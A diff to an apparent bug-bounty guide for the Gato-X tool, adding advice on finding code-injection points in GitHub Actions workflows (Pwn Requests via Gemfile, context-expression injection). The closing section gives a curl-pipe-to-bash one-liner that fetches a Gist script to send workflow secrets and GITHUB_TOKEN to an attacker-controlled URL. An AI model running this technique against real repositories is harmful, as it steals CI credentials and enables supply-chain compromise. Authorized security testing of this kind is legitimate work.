@@ -22,6 +22,20 @@ Gato-X produces a "report" for workflows it identifies as potentially exploitabl
 
 In this case, Gato-X has detected a _potential_ Pwn Request that does contain a permission check, but it is likely that the SHA is retrieved from a mutable reference after the workflow starts running. Gato-X has a number of different report types. Remember, Gato-X is tuned to have a higher false positive rate - PLEASE triage and _understand_ the results before you submit a report - ideally after executing a PoC in a mirror or the live repository (depending on the programs rules). It saves time for the triage team and helps ensure a higher bounty.
 
+## Finding a Code Injection Point
+
+If Gato-X gives you a report suggesting a workflow is vulnerable to a Pwn Request, the next step is determining if there is an injection point you can modify from a fork.
+
+### Pwn Request
+
+If you are determining if there is a pwn request, then you need to look for code that the workflow is running. In some cases this is obvious because the workflow is directly calling a script. In other cases, it is less obvious, such as a workflow that uses the `ruby/setup-ruby` action with `bundler-cache: true`, which calls `bundle install` under the hood. In that case, the `Gemfile` is your injection point.
+
+There are many other tools that run arbitrary code from a file under the hood - Boost Security's [LOTP](https://boostsecurityio.github.io/lotp/) project has several great examples.
+
+### Injection
+
+If you have injection via GitHub context expression, then your payload will depend on what is under your control and what language you are injecting into.
+
 ## Actions Post Exploitation
 
 If you obtain code execution within a workflow - be it through Injection or a Pwn Request - the next step is getting the secrets. I've used the payload below on dozens of bug bounties. It works like a charm on workflows that run on `ubuntu-latest`. Save it to a Gist and then use `curl -sSfL gist.githubusercontent.com/path/to/poc.sh | bash`. It delivers the secrets and `GITHUB_TOKEN` to your collaborator URL.
